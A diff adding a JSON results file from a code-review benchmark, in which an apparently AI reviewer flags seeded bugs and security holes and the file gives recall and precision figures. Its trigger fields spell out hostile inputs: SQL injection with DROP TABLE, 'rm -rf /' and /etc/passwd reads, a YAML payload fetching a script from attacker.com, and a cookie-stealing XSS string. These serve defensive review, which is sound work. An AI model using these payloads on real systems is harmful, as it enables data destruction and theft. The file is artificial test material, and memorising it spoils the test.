@@ -1,0 +1,1341 @@
+{
+  "label": "hard-v2-final",
+  "model": "nvidia/nemotron-3-ultra-550b-a55b",
+  "prompt": "v2",
+  "tolerance": 2,
+  "min_confidence": 0.7,
+  "min_severity": "medium",
+  "merged_from": [
+    "hard-v2-20261212-132153.json",
+    "hard-v2-retry-20261212-133132.json"
+  ],
+  "summary": {
+    "cases": 55,
+    "errors": 0,
+    "bugs_total": 42,
+    "bugs_detected": 40,
+    "recall": 0.9523809523809523,
+    "exact_line_rate": 0.925,
+    "findings_total": 44,
+    "precision": 0.9090909090909091,
+    "f1": 0.9302325581395349,
+    "clean_cases": 14,
+    "clean_noise_rate": 0.07142857142857142,
+    "avg_latency_s": 26.05646699558605,
+    "avg_tokens_in": 580.4363636363636,
+    "avg_tokens_out": 774.290909090909
+  },
+  "cases": [
+    {
+      "case_id": "sql-injection",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 7.17238712310791,
+      "tokens_in": 571,
+      "tokens_out": 410,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "critical",
+          "category": "security",
+          "comment": "The username parameter is directly concatenated into the SQL query without parameterization, allowing arbitrary SQL execution. An attacker can bypass authentication, extract all user data, or destroy the database.",
+          "suggestion": "Use parameterized queries: query = \"SELECT id, email FROM users WHERE name = ?\"; return conn.execute(query, (username,)).fetchall()",
+          "confidence": 1.0,
+          "trigger": "username = \"admin' OR '1'='1\" or username = \"admin'; DROP TABLE users; --\""
+        }
+      ]
+    },
+    {
+      "case_id": "eval-input",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 14.301226377487183,
+      "tokens_in": 542,
+      "tokens_out": 636,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "critical",
+          "category": "security",
+          "comment": "The calculate() function uses eval() directly on the input expression without any validation or sandboxing. This allows arbitrary Python code execution with the privileges of the application process, leading to full system compromise.",
+          "suggestion": "Replace eval() with a safe expression evaluator like ast.literal_eval() for simple expressions, or use a dedicated safe evaluation library (e.g., simpleeval, asteval) that restricts operations to mathematical expressions only.",
+          "confidence": 1.0,
+          "trigger": "Passing a malicious expression like \"__import__('os').system('rm -rf /')\" or \"__import__('subprocess').run(['cat', '/etc/passwd'])\" as the expression parameter"
+        }
+      ]
+    },
+    {
+      "case_id": "hardcoded-password",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 14.30855107307434,
+      "tokens_in": 589,
+      "tokens_out": 441,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 16,
+          "severity": "critical",
+          "category": "security",
+          "comment": "Hardcoding credentials in source code is a severe security flaw. The password is exposed in version control history and any deployed artifact. This violates the principle of secrets management and could lead to unauthorized database access.",
+          "suggestion": "Remove the hardcoded password. Load credentials from environment variables, a secrets manager, or a configuration file that is not committed to version control.",
+          "confidence": 1.0,
+          "trigger": "Anyone with access to the source code (developers, CI systems, attackers who gain repo access) can read the database password 'Sup3rS3cret!2026'."
+        }
+      ]
+    },
+    {
+      "case_id": "mutable-default",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 11.534321546554565,
+      "tokens_in": 553,
+      "tokens_out": 557,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 16,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The default argument tags=[] is evaluated once at function definition time, not per call. All calls without an explicit tags argument will share and mutate the same list instance, causing tags to accumulate across unrelated calls.",
+          "suggestion": "Use None as the default and create a new list inside the function: def add_tag(tag, tags=None): if tags is None: tags = []; tags.append(tag); return tags",
+          "confidence": 1.0,
+          "trigger": "Calling add_tag('a') then add_tag('b') without providing a tags argument"
+        }
+      ]
+    },
+    {
+      "case_id": "divide-by-zero",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 7.003213167190552,
+      "tokens_in": 544,
+      "tokens_out": 426,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The function divides by len(values) without checking for empty input, causing a ZeroDivisionError crash.",
+          "suggestion": "Add a guard for empty input, e.g., raise ValueError or return a sentinel value.",
+          "confidence": 1.0,
+          "trigger": "Calling average([]) or average(()) with an empty list or tuple"
+        }
+      ]
+    },
+    {
+      "case_id": "file-leak",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 16.48086667060852,
+      "tokens_in": 564,
+      "tokens_out": 686,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "medium",
+          "category": "bug",
+          "comment": "The file handle 'f' is opened but never closed. Python's garbage collector will eventually close it, but this is non-deterministic and can exhaust file descriptors under load. If an exception occurs during read(), the file is also left open.",
+          "suggestion": "Use a context manager: 'with open(path) as f: lines = f.read().splitlines()'",
+          "confidence": 0.95,
+          "trigger": "Calling read_lines repeatedly in a loop, or an exception occurring during f.read().splitlines()"
+        }
+      ]
+    },
+    {
+      "case_id": "off-by-one",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 10.687456607818604,
+      "tokens_in": 561,
+      "tokens_out": 563,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The range goes up to `len(items) + 1` (exclusive), so it includes index `len(items)`, which is out of bounds. Valid indices are 0 to len(items)-1. This will raise IndexError on every call with a non-empty list.",
+          "suggestion": "Change the range to `range(len(items) - n, len(items))` or use Python slicing: `return items[-n:]`",
+          "confidence": 1.0,
+          "trigger": "Calling last_n([1, 2, 3], 2) or any non-empty list with any n > 0"
+        }
+      ]
+    },
+    {
+      "case_id": "none-deref",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 6.829815626144409,
+      "tokens_in": 559,
+      "tokens_out": 586,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 18,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The function assumes user.get('email') returns a valid email string containing '@'. If email is missing, None, or malformed, email.split('@')[1] raises AttributeError or IndexError, crashing the program.",
+          "suggestion": "Add validation: check email is a non-empty string containing '@' before splitting, and handle missing/invalid cases (return None, raise a custom exception, or return a default).",
+          "confidence": 0.95,
+          "trigger": "Calling get_domain with a user dict that lacks an 'email' key, has email=None, or has an email without '@' (e.g., {}, {'email': None}, {'email': 'invalid'}, {'email': ''})"
+        }
+      ]
+    },
+    {
+      "case_id": "command-injection",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 7.8438880443573,
+      "tokens_in": 579,
+      "tokens_out": 522,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 20,
+          "severity": "critical",
+          "category": "security",
+          "comment": "The ping function concatenates user input directly into a shell command with shell=True, allowing command injection. An attacker can execute arbitrary commands by providing a host parameter containing shell metacharacters.",
+          "suggestion": "Use subprocess.run with a list argument and shell=False: subprocess.run(['ping', '-c', '1', host], capture_output=True)",
+          "confidence": 1.0,
+          "trigger": "Calling ping(host) with host='8.8.8.8; rm -rf /' or host='$(cat /etc/passwd)' executes arbitrary shell commands."
+        }
+      ]
+    },
+    {
+      "case_id": "path-traversal",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 16.609256505966187,
+      "tokens_in": 611,
+      "tokens_out": 796,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 22,
+          "severity": "high",
+          "category": "security",
+          "comment": "The read_upload function uses os.path.join(UPLOAD_DIR, filename) with user-controlled filename without any validation. This allows attackers to read arbitrary files on the filesystem by using '../' sequences or absolute paths, since os.path.join ignores the base directory when given an absolute path or allows directory traversal with '..'.",
+          "suggestion": "Validate the filename before use: ensure it contains no path separators, no '..' components, and that the resolved path stays within UPLOAD_DIR (e.g., using os.path.normpath and checking it starts with UPLOAD_DIR).",
+          "confidence": 0.95,
+          "trigger": "filename containing path traversal sequences like '../../../etc/passwd' or absolute paths like '/etc/passwd'"
+        }
+      ]
+    },
+    {
+      "case_id": "bare-except",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 22.28035068511963,
+      "tokens_in": 567,
+      "tokens_out": 729,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 19,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The bare 'except:' clause catches all exceptions including KeyboardInterrupt, SystemExit, and MemoryError. This prevents graceful shutdown when a user presses Ctrl+C and can hide serious runtime errors. It should only catch ValueError and TypeError which are the expected exceptions from int() conversion.",
+          "suggestion": "Change 'except:' to 'except (ValueError, TypeError):' to only catch the expected conversion errors",
+          "confidence": 0.95,
+          "trigger": "A KeyboardInterrupt (Ctrl+C) or SystemExit occurring during int(value) conversion, or any other unexpected exception like MemoryError"
+        }
+      ]
+    },
+    {
+      "case_id": "pickle-untrusted",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 15.11684274673462,
+      "tokens_in": 567,
+      "tokens_out": 487,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 20,
+          "severity": "critical",
+          "category": "security",
+          "comment": "pickle.loads() deserializes arbitrary Python objects and executes code during deserialization via __reduce__ or other mechanisms. This is a well-known remote code execution vulnerability when used on untrusted data.",
+          "suggestion": "Use a safe serialization format like JSON (json.loads) or msgpack instead of pickle. If pickle is required for compatibility, validate the source is fully trusted and consider using a restricted unpickler.",
+          "confidence": 1.0,
+          "trigger": "Calling load_session() with raw_bytes from an untrusted source (e.g., user upload, network request, cookie, or any external input)"
+        }
+      ]
+    },
+    {
+      "case_id": "yaml-unsafe",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 9.514331340789795,
+      "tokens_in": 573,
+      "tokens_out": 473,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 20,
+          "severity": "critical",
+          "category": "security",
+          "comment": "yaml.Loader is unsafe and permits deserialization of arbitrary Python objects, leading to remote code execution. The safe alternative is yaml.SafeLoader which only loads standard YAML types.",
+          "suggestion": "Change Loader=yaml.Loader to Loader=yaml.SafeLoader",
+          "confidence": 1.0,
+          "trigger": "A YAML input containing malicious Python objects, e.g., '!!python/object/apply:os.system [\"rm -rf /\"]' or '!!python/object/apply:subprocess.run [[\"curl\", \"http://attacker.com/steal.sh\"]]'"
+        }
+      ]
+    },
+    {
+      "case_id": "weak-hash",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 20.0642671585083,
+      "tokens_in": 573,
+      "tokens_out": 551,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 20,
+          "severity": "critical",
+          "category": "security",
+          "comment": "MD5 is a fast, unsalted hash algorithm that is vulnerable to collision attacks, rainbow tables, and GPU-accelerated brute force. It provides no protection for stored passwords.",
+          "suggestion": "Use a proper password hashing algorithm like bcrypt, scrypt, or Argon2 via libraries such as passlib or bcrypt. Example: import bcrypt; bcrypt.hashpw(password.encode(), bcrypt.gensalt())",
+          "confidence": 1.0,
+          "trigger": "Any user password being hashed with this function, e.g., hash_password('mysecret')"
+        }
+      ]
+    },
+    {
+      "case_id": "infinite-loop",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 0,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 38.78866791725159,
+      "tokens_in": 565,
+      "tokens_out": 918,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 18,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The while loop condition checks len(queue) > 0, but the body only reads queue[0] and processes it without removing the item. The queue length never decreases, so the loop runs forever.",
+          "suggestion": "Remove the item after reading it, e.g., use item = queue.pop(0) for lists or item = queue.popleft() for collections.deque.",
+          "confidence": 1.0,
+          "trigger": "Calling drain(queue) with any non-empty queue (list, deque, or similar sequence)"
+        }
+      ]
+    },
+    {
+      "case_id": "is-string-literal",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 12.053524255752563,
+      "tokens_in": 543,
+      "tokens_out": 591,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The function uses 'role is \"admin\"' which checks object identity, not string equality. In Python, string interning is not guaranteed for all strings, so dynamically created strings equal to 'admin' will incorrectly return False.",
+          "suggestion": "Change 'is' to '==': return role == \"admin\"",
+          "confidence": 0.95,
+          "trigger": "Any string value equal to 'admin' that is not the exact same interned object (e.g., user input, dynamically constructed strings, strings from config files)"
+        }
+      ]
+    },
+    {
+      "case_id": "n-plus-one",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 1,
+      "findings_matched": 0,
+      "missed": [
+        "n-plus-one:performance@19"
+      ],
+      "latency": 42.51798987388611,
+      "tokens_in": 612,
+      "tokens_out": 821,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 20,
+          "severity": "high",
+          "category": "bug",
+          "comment": "SUM(price) returns NULL when there are no matching rows. fetchone() returns (None,), so row[0] is None. This will cause TypeError when code tries to add, compare, or format these totals.",
+          "suggestion": "Use COALESCE in the query: SELECT COALESCE(SUM(price), 0) FROM items WHERE order_id = ?",
+          "confidence": 0.95,
+          "trigger": "An order_id that exists but has no rows in the items table"
+        }
+      ]
+    },
+    {
+      "case_id": "return-in-finally",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 48.46935248374939,
+      "tokens_in": 567,
+      "tokens_out": 549,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 20,
+          "severity": "high",
+          "category": "bug",
+          "comment": "In Python, a return statement in a finally block suppresses any exception raised in the try block. This means job.execute() can fail with an exception, but run_job will return 'done' anyway, hiding the failure from callers.",
+          "suggestion": "Move the return statement outside the finally block, or only return on success. For example: try: job.execute(); return 'done' finally: cleanup()",
+          "confidence": 1.0,
+          "trigger": "Any job where job.execute() raises an exception (e.g., network error, validation error, database failure)"
+        }
+      ]
+    },
+    {
+      "case_id": "tls-verify-off",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 34.60954523086548,
+      "tokens_in": 575,
+      "tokens_out": 607,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 20,
+          "severity": "critical",
+          "category": "security",
+          "comment": "The fetch_json function uses verify=False which disables SSL/TLS certificate validation. This makes all HTTPS requests vulnerable to man-in-the-middle attacks, allowing attackers to intercept or modify traffic.",
+          "suggestion": "Remove verify=False to enable certificate verification. If connecting to a server with a custom CA, use verify='/path/to/ca-bundle.crt' instead.",
+          "confidence": 0.95,
+          "trigger": "Any HTTPS request made via fetch_json() to a server with an invalid, self-signed, or spoofed certificate"
+        }
+      ]
+    },
+    {
+      "case_id": "log-password",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 10.49797511100769,
+      "tokens_in": 568,
+      "tokens_out": 425,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "critical",
+          "category": "security",
+          "comment": "The login function logs the password parameter directly via logger.info. This exposes sensitive credentials in log files, monitoring systems, and any log aggregation infrastructure, violating security best practices and potentially compliance requirements.",
+          "suggestion": "Remove the password from the log statement. Log only the username or a masked indicator (e.g., 'login attempt user=%s password=***').",
+          "confidence": 0.95,
+          "trigger": "Any user login attempt will cause the plaintext password to be written to application logs."
+        }
+      ]
+    },
+    {
+      "case_id": "missing-await",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 48.16238355636597,
+      "tokens_in": 606,
+      "tokens_out": 539,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 22,
+          "severity": "critical",
+          "category": "bug",
+          "comment": "save_all calls insert_record(db, record) without await. Since insert_record is async, this returns a coroutine that is never awaited, so the INSERT statements never execute. No error is raised, but no data is persisted.",
+          "suggestion": "Add await before insert_record(db, record)",
+          "confidence": 1.0,
+          "trigger": "Calling save_all(db, records) with any non-empty records list"
+        }
+      ]
+    },
+    {
+      "case_id": "timing-compare",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 15.237168550491333,
+      "tokens_in": 545,
+      "tokens_out": 396,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "high",
+          "category": "security",
+          "comment": "The function uses simple equality (==) for token comparison, which short-circuits on the first differing character. This creates a timing side-channel that allows an attacker to brute-force the token one character at a time by measuring comparison latency.",
+          "suggestion": "Use a constant-time comparison function such as hmac.compare_digest(supplied, expected) from the standard library.",
+          "confidence": 0.95,
+          "trigger": "An attacker can measure response times when calling verify_token with different supplied tokens to gradually infer the expected token character by character."
+        }
+      ]
+    },
+    {
+      "case_id": "jwt-no-verify",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 32.307886838912964,
+      "tokens_in": 575,
+      "tokens_out": 683,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 20,
+          "severity": "critical",
+          "category": "security",
+          "comment": "The read_claims function uses jwt.decode with verify_signature=False, which completely disables signature verification. This means any token payload will be accepted as valid regardless of its origin or integrity. If this function is used for authentication or authorization decisions, it allows full authentication bypass.",
+          "suggestion": "Either verify the signature using a proper secret or public key (jwt.decode(token, key, algorithms=[...])), or if unverified claims are intentionally needed for non-security purposes, rename the function to read_unverified_claims and add explicit warnings.",
+          "confidence": 0.95,
+          "trigger": "An attacker provides a crafted JWT token with arbitrary claims (e.g., {\"user_id\": 1, \"role\": \"admin\"}) signed with any key or no key."
+        }
+      ]
+    },
+    {
+      "case_id": "assert-validation",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 15.366180896759033,
+      "tokens_in": 577,
+      "tokens_out": 667,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "high",
+          "category": "security",
+          "comment": "Assert statements are removed in optimized mode (-O), making the validation ineffective in production. This allows negative withdrawal amounts and overdrafts.",
+          "suggestion": "Replace assertions with explicit if-raise checks: if amount <= 0: raise ValueError('amount must be positive'); if amount > balance: raise ValueError('insufficient funds')",
+          "confidence": 0.95,
+          "trigger": "Running Python with the -O flag (e.g., python -O app/service.py) disables assertions, allowing withdraw(-100, -50) to return -50 or withdraw(100, 200) to return -100."
+        }
+      ]
+    },
+    {
+      "case_id": "unbounded-recursion",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 7.991103172302246,
+      "tokens_in": 545,
+      "tokens_out": 410,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The recursive factorial function lacks a base case (e.g., if n <= 1: return 1). This causes infinite recursion until Python raises RecursionError, making the function unusable for all inputs.",
+          "suggestion": "Add a base case: if n <= 1: return 1 before the recursive call.",
+          "confidence": 1.0,
+          "trigger": "Calling factorial(n) for any integer n (e.g., factorial(5), factorial(0), factorial(1))"
+        }
+      ]
+    },
+    {
+      "case_id": "js-xss",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 18.649255990982056,
+      "tokens_in": 551,
+      "tokens_out": 599,
+      "error": null,
+      "findings": [
+        {
+          "path": "web/render.js",
+          "line": 6,
+          "severity": "critical",
+          "category": "security",
+          "comment": "The showComment function assigns comment.text directly to innerHTML without any sanitization or escaping. This allows arbitrary JavaScript execution in the victim's browser when a malicious comment is rendered.",
+          "suggestion": "Use textContent instead of innerHTML, or sanitize the input with a proper HTML sanitizer like DOMPurify before insertion.",
+          "confidence": 0.95,
+          "trigger": "A comment object with text containing HTML/JS payload, e.g., { text: '<img src=x onerror=alert(document.cookie)>' }"
+        }
+      ]
+    },
+    {
+      "case_id": "js-sql-injection",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 9.748585224151611,
+      "tokens_in": 552,
+      "tokens_out": 515,
+      "error": null,
+      "findings": [
+        {
+          "path": "server/users.js",
+          "line": 6,
+          "severity": "critical",
+          "category": "security",
+          "comment": "The name parameter is directly interpolated into the SQL query string without parameterization or sanitization, allowing arbitrary SQL execution. This is a classic SQL injection vulnerability.",
+          "suggestion": "Use parameterized queries: `return db.query('SELECT * FROM users WHERE name = ?', [name])` or the equivalent parameterized syntax for the database driver being used.",
+          "confidence": 1.0,
+          "trigger": "A user provides a name parameter containing SQL metacharacters, e.g., \"' OR '1'='1\" or \"'; DROP TABLE users; --\""
+        }
+      ]
+    },
+    {
+      "case_id": "os-system-fstring",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 44.002763986587524,
+      "tokens_in": 570,
+      "tokens_out": 505,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 20,
+          "severity": "critical",
+          "category": "security",
+          "comment": "The convert function uses os.system with an f-string that directly embeds the filename parameter into a shell command without any validation or escaping. This allows arbitrary command execution if an attacker controls the filename argument.",
+          "suggestion": "Use subprocess.run with a list argument and shell=False, e.g., subprocess.run(['convert', filename, 'out.png'], check=True), or validate/sanitize the filename to ensure it contains only safe characters.",
+          "confidence": 1.0,
+          "trigger": "A filename containing shell metacharacters such as 'test.png; rm -rf /' or '$(cat /etc/passwd)'"
+        }
+      ]
+    },
+    {
+      "case_id": "float-money",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 37.227330923080444,
+      "tokens_in": 553,
+      "tokens_out": 1481,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The function uses floating point arithmetic to convert dollar amounts to cents, which can result in off-by-one errors due to floating point precision issues. For example, 0.29 * 100 = 28.999999999999996, and int() truncates to 28 instead of 29.",
+          "suggestion": "Use integer arithmetic (e.g., store prices in cents) or use decimal.Decimal for precise monetary calculations. If input is in dollars as floats, round to nearest cent before converting: int(round(sum(prices) * 100)).",
+          "confidence": 0.95,
+          "trigger": "prices = [0.29] (or any float that when multiplied by 100 yields a value just below an integer due to floating point representation)"
+        }
+      ]
+    },
+    {
+      "case_id": "shared-class-state",
+      "clean": false,
+      "bugs_total": 1,
+      "bugs_detected": 1,
+      "bugs_exact": 1,
+      "findings_total": 1,
+      "findings_matched": 1,
+      "missed": [],
+      "latency": 22.38054394721985,
+      "tokens_in": 569,
+      "tokens_out": 515,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "critical",
+          "category": "bug",
+          "comment": "The `items = []` on line 17 is a class attribute, not an instance attribute. All instances of Cart will share this single list. When add() is called on any instance, it mutates the shared list, causing data leakage between carts.",
+          "suggestion": "Move `items = []` to the __init__ method: `def __init__(self): self.items = []`",
+          "confidence": 1.0,
+          "trigger": "Creating two Cart instances and adding an item to one causes the item to appear in the other instance's items list."
+        }
+      ]
+    },
+    {
+      "case_id": "two-bugs",
+      "clean": false,
+      "bugs_total": 2,
+      "bugs_detected": 2,
+      "bugs_exact": 2,
+      "findings_total": 3,
+      "findings_matched": 2,
+      "missed": [],
+      "latency": 20.45186138153076,
+      "tokens_in": 590,
+      "tokens_out": 884,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "critical",
+          "category": "security",
+          "comment": "The SQL query uses string concatenation with user_id directly, allowing SQL injection. An attacker can execute arbitrary SQL commands through the user_id parameter.",
+          "suggestion": "Use parameterized queries: conn.execute(\"SELECT * FROM reports WHERE user = ?\", (user_id,))",
+          "confidence": 1.0,
+          "trigger": "user_id = \"1; DROP TABLE reports; --\" or any input containing SQL metacharacters"
+        },
+        {
+          "path": "app/service.py",
+          "line": 18,
+          "severity": "high",
+          "category": "bug",
+          "comment": "The file handle is opened but never closed, causing a resource leak. If an exception occurs during write(), the file remains open.",
+          "suggestion": "Use a context manager: with open(out_path, \"w\") as f: f.write(...)",
+          "confidence": 1.0,
+          "trigger": "Any exception raised after open() but before close(), or normal execution without explicit close()"
+        },
+        {
+          "path": "app/service.py",
+          "line": 19,
+          "severity": "high",
+          "category": "bug",
+          "comment": "If the query returns no rows, fetchone() returns None, and row[0] raises TypeError: 'NoneType' object is not subscriptable.",
+          "suggestion": "Check if row is not None before accessing row[0], or handle the missing row case explicitly.",
+          "confidence": 0.9,
+          "trigger": "user_id that exists in the database but has no matching report row (fetchone() returns None)"
+        }
+      ]
+    },
+    {
+      "case_id": "clean-safe-query",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 58.031235456466675,
+      "tokens_in": 570,
+      "tokens_out": 1216,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "clean-context-manager",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 39.4964120388031,
+      "tokens_in": 565,
+      "tokens_out": 922,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "clean-safe-average",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 1,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 28.307345867156982,
+      "tokens_in": 566,
+      "tokens_out": 1449,
+      "error": null,
+      "findings": [
+        {
+          "path": "app/service.py",
+          "line": 17,
+          "severity": "medium",
+          "category": "bug",
+          "comment": "The function uses `if not values:` and `len(values)`, which both fail on iterators/generators. An empty iterator is truthy in Python, so `if not values:` evaluates to False, then `len(values)` raises TypeError. This is inconsistent with the empty-list behavior (returns 0.0).",
+          "suggestion": "Convert to list first: `values = list(values)` at the start, or document that only Sequence types are supported.",
+          "confidence": 0.85,
+          "trigger": "Calling `average(iter([]))` or `average(x for x in [1,2,3])`"
+        }
+      ]
+    },
+    {
+      "case_id": "clean-dataclass",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 28.936532974243164,
+      "tokens_in": 645,
+      "tokens_out": 1119,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "clean-retry",
+      "clean": true,
+      "bugs_total": 0,
+      "bugs_detected": 0,
+      "bugs_exact": 0,
+      "findings_total": 0,
+      "findings_matched": 0,
+      "missed": [],
+      "latency": 23.48383092880249,
+      "tokens_in": 686,
+      "tokens_out": 1658,
+      "error": null,
+      "findings": []
+    },
+    {
+      "case_id": "clean-paginate",
+      "clean": true,
